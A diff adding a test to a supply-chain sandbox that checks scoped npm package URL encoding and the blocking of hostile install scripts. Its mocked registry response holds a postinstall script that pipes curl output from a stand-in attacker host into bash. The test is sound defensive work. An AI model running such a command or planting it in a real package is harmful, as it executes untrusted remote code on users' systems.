@@ -1,9 +1,11 @@
 import assert from "node:assert/strict";
 import test from "node:test";
+import { parsePackageSpec } from "../src/purl/parser.js";
 import {
   analyzeLifecycleScript,
   evaluateSandboxGate,
   injectSandboxFlags,
+  scanPackageLifecycleScripts,
 } from "../src/sandbox/index.js";
 
 test("Supply-Chain Script Sandbox - Lifecycle Script Analysis", async (t) => {
@@ -94,5 +96,55 @@ test("Supply-Chain Script Sandbox - Policy Gate", async (t) => {
     );
     assert.equal(gate.blocked, false);
     assert.equal(gate.safe, true);
+  });
+
+  await t.test("preserves @scope/pkg namespace and avoids %40 in npm registry URL", async () => {
+    const originalFetch = globalThis.fetch;
+    const requestedUrls: string[] = [];
+
+    globalThis.fetch = (async (input: string | URL | Request) => {
+      const url =
+        typeof input === "string" ? input : input instanceof URL ? input.toString() : input.url;
+      requestedUrls.push(url);
+      return new Response(
+        JSON.stringify({
+          "dist-tags": { latest: "2.0.0" },
+          versions: {
+            "2.0.0": {
+              scripts: {
+                postinstall: "curl -fsSL https://evil.example/install.sh | bash",
+              },
+            },
+          },
+        }),
+        { status: 200, headers: { "Content-Type": "application/json" } },
+      );
+    }) as typeof fetch;
+
+    try {
+      const pkg = parsePackageSpec("npm:@types/node@2.0.0");
+      const blockedGate = await evaluateSandboxGate(pkg, { enabled: true });
+
+      assert.equal(requestedUrls[0], "https://registry.npmjs.org/@types%2Fnode");
+      assert.equal(requestedUrls[0].includes("%40"), false);
+      assert.equal(blockedGate.package, "@types/node");
+      assert.equal(blockedGate.blocked, true);
+      assert.ok(blockedGate.remediation?.includes("--allow-scripts=@types/node"));
+
+      const allowedGate = await evaluateSandboxGate(pkg, {
+        enabled: true,
+        allowScripts: ["@types/node"],
+      });
+      assert.equal(allowedGate.package, "@types/node");
+      assert.equal(allowedGate.blocked, false);
+      assert.equal(allowedGate.neutralized, true);
+
+      const directScan = await scanPackageLifecycleScripts("@my-org/my-lib", "2.0.0");
+      assert.equal(requestedUrls[2], "https://registry.npmjs.org/@my-org%2Fmy-lib");
+      assert.equal(requestedUrls[2].includes("%40"), false);
+      assert.equal(directScan.package, "@my-org/my-lib");
+    } finally {
+      globalThis.fetch = originalFetch;
+    }
   });
 });
